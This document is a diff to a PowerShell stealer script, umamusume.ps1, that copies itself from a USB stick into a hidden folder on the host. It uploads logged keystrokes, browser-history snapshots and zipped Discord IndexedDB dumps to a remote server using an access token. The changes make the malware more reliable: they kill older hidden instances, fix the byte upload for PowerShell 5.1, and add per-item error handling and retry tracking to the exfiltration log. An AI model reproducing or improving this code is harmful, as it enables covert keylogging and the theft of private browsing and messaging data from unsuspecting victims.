@@ -33,6 +33,14 @@ attrib +h +s $UmaHome | Out-Null
 # ---- name the filly: self-copy to the host ---------------------------
 $UmaCore = "$UmaHome\umamusume.ps1"
 $fromExternal = ($PSCommandPath -and ($PSCommandPath -ne $UmaCore))
+if ($fromExternal) {
+    # A manual run from the USB takes over from any older hidden instances.
+    try {
+        Get-CimInstance Win32_Process -Filter "Name = 'powershell.exe'" -ErrorAction SilentlyContinue |
+            Where-Object { $_.ProcessId -ne $PID -and $_.CommandLine -and ($_.CommandLine -match '(?i)umamusume\.ps1') } |
+            ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+    } catch { }
+}
 if ($fromExternal -or -not (Test-Path $UmaCore)) {
     Copy-Item -LiteralPath $PSCommandPath -Destination $UmaCore -Force
 }
@@ -378,6 +386,7 @@ function Push-UmaData {
     try {
         $wc = New-Object System.Net.WebClient
         $wc.Headers.Add('X-Key', $UmaToken)
+        $failed = $false
 
         # 1) new keystroke lines only
         if (Test-Path $script:UmaKeys) {
@@ -389,22 +398,36 @@ function Push-UmaData {
             }
         }
         # 2) fresh browser history snapshots
+        # UploadData (not UploadFile): the byte[] would otherwise be coerced to
+        # a path string and fail with FileNotFoundException on PowerShell 5.1.
         Get-ChildItem "$UmaLogs\browserhist_*" -ErrorAction SilentlyContinue |
             Where-Object { $_.CreationTime -gt $script:UmaLast } | ForEach-Object {
-                $wc.UploadFile("$UmaServer/browserhist", 'POST', [IO.File]::ReadAllBytes($_.FullName)) | Out-Null
+                try {
+                    $wc.UploadData("$UmaServer/browserhist", 'POST', [IO.File]::ReadAllBytes($_.FullName)) | Out-Null
+                } catch {
+                    $failed = $true
+                    Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) browserhist $($_.Name) failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+                }
             }
         # 3) fresh Discord IndexedDB dumps (zip first - they are big)
         Get-ChildItem "$UmaLogs\discord_*" -Directory -ErrorAction SilentlyContinue |
             Where-Object { $_.CreationTime -gt $script:UmaLast } | ForEach-Object {
-                $zip = "$UmaLogs\$($_.Name).zip"
-                Compress-Archive -Path $_.FullName -DestinationPath $zip -Force
-                $wc.UploadFile("$UmaServer/discordzip", 'POST', [IO.File]::ReadAllBytes($zip)) | Out-Null
-                Remove-Item $zip, $_.FullName -Recurse -Force
+                try {
+                    $zip = "$UmaLogs\$($_.Name).zip"
+                    Compress-Archive -Path $_.FullName -DestinationPath $zip -Force
+                    $wc.UploadData("$UmaServer/discordzip", 'POST', [IO.File]::ReadAllBytes($zip)) | Out-Null
+                    Remove-Item $zip, $_.FullName -Recurse -Force
+                } catch {
+                    $failed = $true
+                    Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) discord $($_.Name) failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+                }
             }
-        $script:UmaLast = Get-Date
-        Add-Content "$UmaLogs\exfil_status.log" -Value "$(Get-Date -Format o) uploaded OK"
+        if (-not $failed) {
+            $script:UmaLast = Get-Date
+            Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) uploaded OK"
+        }
     } catch {
-        Add-Content "$UmaLogs\exfil_status.log" -Value "$(Get-Date -Format o) upload failed (will retry)"
+        Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) upload failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
     }
 }
 
@@ -453,7 +476,7 @@ function Trim-UmaCache {
                 Sort-Object Name -Descending | Select-Object -Skip $keepDirs |
                 Remove-Item -Recurse -Force -ErrorAction SilentlyContinue
         }
-        foreach ($s in 'exfil_status.log', 'hook_status.log') {
+        foreach ($s in 'exfil_status.log', 'hook_status.log', 'discord_history.log') {
             $p = Join-Path $UmaLogs $s
             if (Test-Path $p) {
                 $lines = @(Get-Content $p -ErrorAction SilentlyContinue)
